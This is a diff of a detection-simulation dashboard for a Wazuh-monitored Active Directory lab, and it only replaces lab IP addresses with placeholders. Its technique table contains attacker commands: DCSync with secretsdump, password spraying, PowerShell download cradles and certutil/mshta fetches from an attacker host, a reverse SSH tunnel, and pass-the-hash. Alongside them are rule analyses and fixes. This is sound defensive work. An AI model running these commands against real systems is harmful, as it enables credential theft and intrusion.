@@ -562,7 +562,7 @@ main{display:flex;flex:1;overflow:hidden;gap:0}
 
   <!-- TOPOLOGY -->
   <div class="topo-panel">
-    <div class="panel-title">◈ Lab Topology · 192.168.56.0/24</div>
+    <div class="panel-title">◈ Lab Topology · &lt;lab-subnet&gt;</div>
     <svg id="topo-svg" viewBox="0 0 280 420" xmlns="http://www.w3.org/2000/svg">
       <defs>
         <marker id="arr" markerWidth="6" markerHeight="6" refX="3" refY="3" orient="auto">
@@ -588,34 +588,34 @@ main{display:flex;flex:1;overflow:hidden;gap:0}
       <circle id="node-atk" cx="60" cy="70" r="22" fill="#1a0d10" stroke="#e94560" stroke-width="1.5"/>
       <text x="60" y="67" text-anchor="middle" font-size="18" fill="#e94560">⚡</text>
       <text x="60" y="104" text-anchor="middle" class="node-label" fill="#e94560">Attacker</text>
-      <text x="60" y="116" text-anchor="middle" class="node-ip">192.168.56.3</text>
+      <text x="60" y="116" text-anchor="middle" class="node-ip">&lt;attacker-ip&gt;</text>
       <text x="60" y="126" text-anchor="middle" class="node-ip">impacket 0.13.1</text>
 
       <!-- KINGSLANDING -->
       <circle id="node-dc" cx="140" cy="185" r="26" fill="#0d1a0d" stroke="#3fb950" stroke-width="1.5"/>
       <text x="140" y="181" text-anchor="middle" font-size="20" fill="#3fb950">🏰</text>
       <text x="140" y="224" text-anchor="middle" class="node-label" fill="#3fb950">KINGSLANDING</text>
-      <text x="140" y="236" text-anchor="middle" class="node-ip">192.168.56.10 · DC01</text>
+      <text x="140" y="236" text-anchor="middle" class="node-ip">&lt;dc01-ip&gt; · DC01</text>
       <text x="140" y="246" text-anchor="middle" class="node-ip">Win Server 2019 · Enterprise CA</text>
 
       <!-- WINTERFELL -->
       <circle id="node-wf" cx="220" cy="195" r="16" fill="#0d131a" stroke="#30363d" stroke-width="1"/>
       <text x="220" y="192" text-anchor="middle" font-size="13" fill="#555">🏰</text>
       <text x="220" y="225" text-anchor="middle" class="node-label" fill="#444">WINTERFELL</text>
-      <text x="220" y="235" text-anchor="middle" font-size="8" fill="#333">192.168.56.11</text>
+      <text x="220" y="235" text-anchor="middle" font-size="8" fill="#333">&lt;dc02-ip&gt;</text>
 
       <!-- CASTELBLACK -->
       <circle id="node-cb" cx="60" cy="225" r="14" fill="#0d131a" stroke="#30363d" stroke-width="1"/>
       <text x="60" y="222" text-anchor="middle" font-size="12" fill="#555">🏰</text>
       <text x="60" y="252" text-anchor="middle" class="node-label" fill="#444">CASTELBLACK</text>
-      <text x="60" y="262" text-anchor="middle" font-size="8" fill="#333">192.168.56.22</text>
+      <text x="60" y="262" text-anchor="middle" font-size="8" fill="#333">&lt;srv02-ip&gt;</text>
 
       <!-- Wazuh Manager -->
       <rect id="node-wazuh" x="100" y="300" width="80" height="50" rx="5"
         fill="#0d1117" stroke="#58a6ff" stroke-width="1.5"/>
       <text x="140" y="323" text-anchor="middle" font-size="10" fill="#58a6ff">◈ WAZUH</text>
       <text x="140" y="337" text-anchor="middle" font-size="8" fill="#8b949e">Manager + Indexer</text>
-      <text x="140" y="348" text-anchor="middle" font-size="8" fill="#444">192.168.56.50</text>
+      <text x="140" y="348" text-anchor="middle" font-size="8" fill="#444">&lt;wazuh-host&gt;</text>
 
       <!-- Legend -->
       <rect x="10" y="370" width="260" height="44" rx="4" fill="#161b22" stroke="#30363d" stroke-width="1"/>
@@ -646,7 +646,7 @@ main{display:flex;flex:1;overflow:hidden;gap:0}
       <div style="font-size:36px">◈</div>
       <div class="idle-title">ravens-watch · Detection Simulation</div>
       <div class="idle-sub">59 ground-truth rows · 8 attack phases · Wazuh 4.14.10</div>
-      <div class="idle-sub" style="color:#444;font-size:11px">sevenkingdoms.local · 192.168.56.0/24</div>
+      <div class="idle-sub" style="color:#444;font-size:11px">sevenkingdoms.local · &lt;lab-subnet&gt;</div>
       <button class="idle-btn" onclick="togglePlay()">▶ Start Simulation</button>
     </div>
 
@@ -972,7 +972,7 @@ const TECHNIQUES = [
   // Phase 1 — Recon
   {phase:1,row:1,  label:"mal",mitre:"T1087.002",name:"Kerberos User Enumeration",
    telemetry:"EID 4768 ×28",  rule:"100340",lvl:10, verdict:"tp",  alerts:8,
-   tool:"kerbrute / GetNPUsers.py", cmd:"kerbrute userenum --dc 192.168.56.10 -d sevenkingdoms.local users.txt",
+   tool:"kerbrute / GetNPUsers.py", cmd:"kerbrute userenum --dc <dc01-ip> -d sevenkingdoms.local users.txt",
    chain:"Pre-Chain", category:"Detected", defVerdict:"fn",
    defNote:"4768 not in stock Windows rules; pattern-matched by custom 100340",
    why:"Custom rule 100340 detects the AS-REQ burst by keying on EID 4768 volume. Stock Wazuh has no 4768 rule.",
@@ -980,7 +980,7 @@ const TECHNIQUES = [
 
   {phase:1,row:2,  label:"mal",mitre:"T1087.002",name:"RID Cycling (SAMR)",
    telemetry:"EID 4625 ×7",   rule:"100374",lvl:13, verdict:"tp",  alerts:6,
-   tool:"lookupsid.py (impacket)", cmd:"lookupsid.py sevenkingdoms.local/vagrant:[REDACTED]@192.168.56.10",
+   tool:"lookupsid.py (impacket)", cmd:"lookupsid.py sevenkingdoms.local/vagrant:[REDACTED]@<dc01-ip>",
    chain:"Pre-Chain", category:"Detected", defVerdict:"fn",
    defNote:"Frequency threshold on 4625 is a custom correlation — stock rule is a single-event check",
    why:"lookupsid.py cycles RIDs 500–2000 to enumerate all users/groups. EID 4625 fires per lookup; custom rule 100374 correlates the burst.",
@@ -988,7 +988,7 @@ const TECHNIQUES = [
 
   {phase:1,row:3,  label:"mal",mitre:"T1110.003",name:"Password Spray",
    telemetry:"EID 4625 ×7",   rule:"100374",lvl:13, verdict:"tp",  alerts:6,
-   tool:"sprayhound / crackmapexec", cmd:"crackmapexec smb 192.168.56.10 -u users.txt -p '<REDACTED>'",
+   tool:"sprayhound / crackmapexec", cmd:"crackmapexec smb <dc01-ip> -u users.txt -p '<REDACTED>'",
    chain:"Pre-Chain", category:"Detected", defVerdict:"fn",
    defNote:"Low-and-slow spread avoids stock lockout threshold; custom 100374 catches it",
    why:"1 attempt per user keeps below lockoutThreshold=5. Custom 100374 correlates failures across users in a time window; stock rule only checks per-user count.",
@@ -1004,7 +1004,7 @@ const TECHNIQUES = [
 
   {phase:1,row:24, label:"mal",mitre:"T1087.002",name:"LDAP Search Flood",
    telemetry:"EID 1644 ×686", rule:"100354",lvl:13, verdict:"tp",  alerts:35,
-   tool:"ldapsearch / BloodHound", cmd:"ldapsearch -H ldap://192.168.56.10 -b 'DC=sevenkingdoms,DC=local' '(objectClass=*)'",
+   tool:"ldapsearch / BloodHound", cmd:"ldapsearch -H ldap://<dc01-ip> -b 'DC=sevenkingdoms,DC=local' '(objectClass=*)'",
    chain:"Pre-Chain", category:"Detected", defVerdict:"fn",
    defNote:"EID 1644 (LDAP diagnostics) not forwarded in default Windows config; custom 100354 targets it",
    why:"EID 1644 is generated by the DC's LDAP diagnostic channel only when enabled. Custom 100354 catches expensive search patterns. Stock Wazuh never configured for 1644.",
@@ -1177,7 +1177,7 @@ const TECHNIQUES = [
   // Phase 4 — Cred Access
   {phase:4,row:10, label:"mal",mitre:"T1003.006",name:"DCSync DRSUAPI",
    telemetry:"EID 4662 ×67",  rule:"100102",lvl:14, verdict:"tp",  alerts:43,
-   tool:"secretsdump.py (impacket)", cmd:"secretsdump.py -just-dc-user 'SEVENKINGDOMS/krbtgt' sevenkingdoms.local/Administrator:...@192.168.56.10",
+   tool:"secretsdump.py (impacket)", cmd:"secretsdump.py -just-dc-user 'SEVENKINGDOMS/krbtgt' sevenkingdoms.local/Administrator:...@<dc01-ip>",
    chain:"Chain 1 Step 1", category:"Detected", defVerdict:"fn",
    defNote:"EID 4662 (Directory Access) not in default Wazuh Windows rules; custom 100102 keys on replication GUIDs",
    why:"DCSync abuses DRSUAPI to request password hashes directly from the DC's replication channel. EID 4662 fires for each object replicated. Custom rule 100102 matches the specific Directory Access GUIDs (DS-Replication-Get-Changes). Key finding: vagrant inherits replication rights via BUILTIN\\Administrators — DCSync works without being a Domain Admin.",
@@ -1209,7 +1209,7 @@ const TECHNIQUES = [
 
   {phase:4,row:33, label:"mal",mitre:"T1003",    name:"PS Credential Tooling",
    telemetry:"EID 4104 ×329", rule:"100314",lvl:14, verdict:"tp",  alerts:3,
-   tool:"PowerShell (Invoke-Mimikatz / Invoke-Kerberoast)", cmd:"IEX (New-Object Net.WebClient).DownloadString('http://192.168.56.3/Invoke-Kerberoast.ps1'); Invoke-Kerberoast",
+   tool:"PowerShell (Invoke-Mimikatz / Invoke-Kerberoast)", cmd:"IEX (New-Object Net.WebClient).DownloadString('http://<attacker-ip>/Invoke-Kerberoast.ps1'); Invoke-Kerberoast",
    chain:"Chain 1", category:"Detected", defVerdict:"fn",
    defNote:"Script block logging (4104) not enabled by default on most Windows builds; no stock rule",
    why:"Script block logging (EID 4104) captures each PowerShell script block before execution, even when obfuscated. Requires enabling via GPO (HKLM\\...\\PowerShell\\ScriptBlockLogging). Custom 100314 matches credential-theft tool signatures in the script block content.",
@@ -1274,7 +1274,7 @@ const TECHNIQUES = [
 
   {phase:5,row:29, label:"mal",mitre:"T1036.005",name:"Vendor Masquerade LOLBAS",
    telemetry:"EID 4688 ×?",   rule:"100151",lvl:10, verdict:"tp",  alerts:13,
-   tool:"mshta.exe + certutil.exe (LOLBins)", cmd:"mshta.exe http://192.168.56.3/evil.hta && certutil.exe -urlcache -split -f http://192.168.56.3/payload.exe C:\\Temp\\payload.exe",
+   tool:"mshta.exe + certutil.exe (LOLBins)", cmd:"mshta.exe http://<attacker-ip>/evil.hta && certutil.exe -urlcache -split -f http://<attacker-ip>/payload.exe C:\\Temp\\payload.exe",
    chain:"Chain 6", category:"Detected", defVerdict:"fn",
    defNote:"mshta + certutil chain is custom-rule detection; no stock LOLBAS coverage",
    why:"LOLBAS (Living Off the Land Binaries) abuse legitimate Windows executables for malicious purposes. mshta.exe loads HTA files, certutil.exe can download files. Both are Microsoft-signed. Custom 100151 fires on process creations matching known LOLBin patterns with network activity.",
@@ -1290,7 +1290,7 @@ const TECHNIQUES = [
 
   {phase:5,row:32, label:"mal",mitre:"T1059.001",name:"PS Download Cradle",
    telemetry:"EID 4104 ×372", rule:"100313",lvl:11, verdict:"tp",  alerts:7,
-   tool:"PowerShell IEX / Net.WebClient", cmd:"IEX (New-Object Net.WebClient).DownloadString('http://192.168.56.3/payload.ps1')",
+   tool:"PowerShell IEX / Net.WebClient", cmd:"IEX (New-Object Net.WebClient).DownloadString('http://<attacker-ip>/payload.ps1')",
    chain:"Chain 1", category:"Detected", defVerdict:"fn",
    defNote:"IEX / Invoke-Expression in script block — custom 100313; no stock rule",
    why:"IEX (Invoke-Expression) with DownloadString creates an in-memory execution chain: HTTP download → string → execute — no file on disk. Script block logging (EID 4104) captures the full text. Custom 100313 matches IEX + net.WebClient / Invoke-RestMethod patterns.",
@@ -1298,7 +1298,7 @@ const TECHNIQUES = [
 
   {phase:5,row:31, label:"mal",mitre:"T1572",    name:"Reverse SSH Tunnel",
    telemetry:"EID 4688 ×5",   rule:"100390",lvl:15, verdict:"fn",  alerts:0,
-   tool:"ssh.exe (OpenSSH built-in)", cmd:"ssh -N -D 1080 user@192.168.56.3  # SOCKS proxy",
+   tool:"ssh.exe (OpenSSH built-in)", cmd:"ssh -N -D 1080 user@<attacker-ip>  # SOCKS proxy",
    chain:"Post-Chain", category:"Rule Defect", defVerdict:"fn",
    defNote:"SSH.exe invocation not in stock rules; custom 100390 regex also missed -N -D tunnel shape",
    why:"BUG IN RULE 100390: The regex matches ssh flags -L (local forward) and -R (remote forward) but not -N -D (no-command + SOCKS proxy). The command was captured in EID 4688. Fix: extend the regex to match -D (dynamic/SOCKS) and -N (no remote command) flag combinations.",
@@ -1356,7 +1356,7 @@ const TECHNIQUES = [
   // Phase 7 — Benign Baseline
   {phase:7,row:34, label:"ben",mitre:"—",         name:"RDP as Domain Admin",
    telemetry:"EID 4648 ×4",   rule:"100184",lvl:9,  verdict:"fp",  alerts:4,
-   tool:"mstsc.exe", cmd:"mstsc /v:192.168.56.10 /admin",
+   tool:"mstsc.exe", cmd:"mstsc /v:<dc01-ip> /admin",
    chain:"Benign", category:"FP", defVerdict:"fp",
    defNote:"Stock Wazuh has explicit-credentials rule for 4648 — false positive in both",
    why:"EID 4648 (Explicit Credentials Logon) fires when credentials are explicitly passed. Legitimate DA RDP is indistinguishable from Pass-the-Ticket use at the event level. Rule 100184 fires in both stock and custom. Needs host/time-window context to suppress legitimate admin RDP.",
@@ -1445,7 +1445,7 @@ const TECHNIQUES = [
 
   {phase:8,row:64, label:"mal",mitre:"T1562.001",name:"Rogue Agent Enrolment (no authd password)",
    telemetry:"authd.log enrol",  rule:"none",  lvl:0,  verdict:"fn",  alerts:0,
-   tool:"OSSEC/Wazuh agent binary", cmd:"OSSEC A:'rogue-agent' V:'v4.7.0' IP:'192.168.56.3'  # → agent 006 added",
+   tool:"OSSEC/Wazuh agent binary", cmd:"OSSEC A:'rogue-agent' V:'v4.7.0' IP:'<attacker-ip>'  # → agent 006 added",
    chain:"Chain 5", category:"No Coverage", defVerdict:"fn",
    defNote:"use_password=no; authd.pass absent; unauthenticated TLS enrolment accepted from non-GOAD host with no AD credentials — no alert on enrolment itself",
    why:"Wazuh authd (port 1515) had use_password=no with no authd.pass file. Any host could enrol as an agent with just a TLS connection — no AD credentials, no shared secret, no approval. Rogue agent 006 was added to client.keys and confirmed on the manager. A trusted rogue agent can inject fabricated events attributed to legitimate-looking agent names, poisoning the entire detection record. Fix: set use_password=yes, distribute authd.pass securely, block 1515 at the firewall to non-GOAD hosts.",
@@ -1471,7 +1471,7 @@ const TECHNIQUES = [
 
   {phase:9,row:67, label:"mal",mitre:"T1021.002",name:"SMBExec ADMIN$ Output Channel",
    telemetry:"EID 5145 ×3",       rule:"100632",lvl:13, verdict:"tp",  alerts:3,
-   tool:"smbexec.py (impacket)", cmd:"smbexec.py sevenkingdoms.local/vagrant:vagrant@192.168.56.10",
+   tool:"smbexec.py (impacket)", cmd:"smbexec.py sevenkingdoms.local/vagrant:vagrant@<dc01-ip>",
    chain:"Post-Chain", category:"Detected", defVerdict:"fn",
    defNote:"EID 5145 not in stock rules; custom 100632 keys on ADMIN$ share + __ prefix fingerprint — the tool's exclusive signature",
    why:"smbexec.py writes command output to \\\\target\\ADMIN$\\__<random> and reads it back. The __ prefix on a file inside ADMIN$ has no legitimate use — it is smbexec's fingerprint. EID 5145 (Detailed File Share) records this. Rule 100632 caught it 3/3 in live testing against castelblack. Requires Detailed File Share audit policy enabled. Field name casing (relativeTargetName, capital T) was a defect caught by live testing — fixed.",
@@ -1479,7 +1479,7 @@ const TECHNIQUES = [
 
   {phase:9,row:68, label:"mal",mitre:"T1021.002",name:"Admin Share Access Off-Box (C$)",
    telemetry:"EID 5145 ×220",     rule:"100633",lvl:10, verdict:"tp",  alerts:220,
-   tool:"net use / CrackMapExec", cmd:"net use \\\\192.168.56.10\\C$ && crackmapexec smb 192.168.56.10 -u vagrant -p vagrant --shares",
+   tool:"net use / CrackMapExec", cmd:"net use \\\\<dc01-ip>\\C$ && crackmapexec smb <dc01-ip> -u vagrant -p vagrant --shares",
    chain:"Post-Chain", category:"Detected", defVerdict:"fn",
    defNote:"EID 5145 not in stock rules; custom 100633 fires on C$/ADMIN$/D$ access from non-loopback IPs — high-volume FP risk for legitimate DA activity",
    why:"Administrative share access (C$, ADMIN$, D$) from non-loopback IPs is captured by EID 5145. Rule 100633 excludes 127.0.0.1/::1 to suppress local service traffic but fires on any off-box access. Legitimate admin use is indistinguishable from lateral movement in a single event (similar to SYSVOL row 43). 220 hits live-tested against castelblack. Rule 100634 (frequency gate: 10+ paths in 60s from one IP) uses same_field:win.eventdata.ipAddress rather than same_source_ip (which does not work on Windows events — proven: 110 events → 0 firings before fix).",
@@ -1487,7 +1487,7 @@ const TECHNIQUES = [
 
   {phase:9,row:69, label:"excl",mitre:"T1649",   name:"ESC8 ADCS HTTP Relay",
    telemetry:"EID 4887 ×0 (no CA in lab)", rule:"100631",lvl:12, verdict:"excl", alerts:0,
-   tool:"certipy relay (Certipy-AD)", cmd:"certipy relay -ca 192.168.56.10 -template DomainController",
+   tool:"certipy relay (Certipy-AD)", cmd:"certipy relay -ca <dc01-ip> -template DomainController",
    chain:"Chain 7 (blocked)", category:"Excluded", defVerdict:"excl",
    defNote:"EXCLUDED: no enterprise CA role in sevenkingdoms.local; EID 4887 never emitted; rules 100630/100631 logtest-verified only",
    why:"ESC8 relays NTLM authentication to a CA's HTTP enrolment endpoint. The sevenkingdoms.local lab has no ADCS role — EID 4887 (certificate issued) is never generated. Rules 100630/100631 pass wazuh-logtest but have never fired in production. Same root cause as row 47 (ESC7). The CA prerequisite must be provisioned for this coverage to activate.",
@@ -1503,7 +1503,7 @@ const TECHNIQUES = [
 
   {phase:9,row:71, label:"mal",mitre:"T1047",    name:"WMI Lateral Movement (wmiexec)",
    telemetry:"Sysmon EID 1 ×1 (WmiPrvSE→cmd)", rule:"100642",lvl:12, verdict:"tp",  alerts:1,
-   tool:"wmiexec.py (impacket)", cmd:"wmiexec.py sevenkingdoms.local/vagrant:vagrant@192.168.56.10 \"whoami\"",
+   tool:"wmiexec.py (impacket)", cmd:"wmiexec.py sevenkingdoms.local/vagrant:vagrant@<dc01-ip> \"whoami\"",
    chain:"Post-Chain", category:"Detected", defVerdict:"fn",
    defNote:"WmiPrvSE→cmd.exe parent-child not in stock rules; 100642 is standalone (decoded_as:windows_eventchannel) because WmiPrvSE events set no rule group — if_sid:61603 chain fires 0 times for this parent",
    why:"wmiexec.py uses WMI to spawn cmd.exe remotely; the parent-child (WmiPrvSE→cmd) is captured by Sysmon EID 1. CRITICAL: if_sid:61603 and if_group:sysmon_event1 both fire 0 times for WmiPrvSE-parented cmd.exe (no rule group set — root cause unknown in analysisd). Rule 100642 uses decoded_as:windows_eventchannel (standalone) and matches directly. logtest-verified with real event JSON.",
@@ -1511,7 +1511,7 @@ const TECHNIQUES = [
 
   {phase:9,row:72, label:"mal",mitre:"T1550.002",name:"Pass-the-Hash (NTLM logon type 3)",
    telemetry:"EID 4624 type-3 NTLM ×0", rule:"100646",lvl:12, verdict:"fn",  alerts:0,
-   tool:"CrackMapExec --hash / pth-winexe", cmd:"crackmapexec smb 192.168.56.10 -u vagrant -H :aad3b435b51404eeaad3b435b51404ee:NTLM_HASH",
+   tool:"CrackMapExec --hash / pth-winexe", cmd:"crackmapexec smb <dc01-ip> -u vagrant -H :aad3b435b51404eeaad3b435b51404ee:NTLM_HASH",
    chain:"Post-Chain", category:"No Coverage", defVerdict:"fn",
    defNote:"Rule 100646 deployed and logtest-verified; zero NTLM type-3 events in this lab — Kerberos is preferred; PtH via NTLM is largely blocked at the protocol level",
    why:"Pass-the-Hash produces EID 4624 logon type 3 with AuthenticationPackageName=NTLM. Rule 100646 gates on this correctly, excluding machine accounts and DC/loopback IPs. However, the GOAD lab enforces Kerberos as the preferred protocol — NTLM type-3 events from the attacker were not generated during the engagement. The rule is logtest-verified but never fired. NOTE: RC4 is also blocked in this environment (TGT_REVOKED for RC4 tickets), so NTLM PtH is doubly inhibited.",
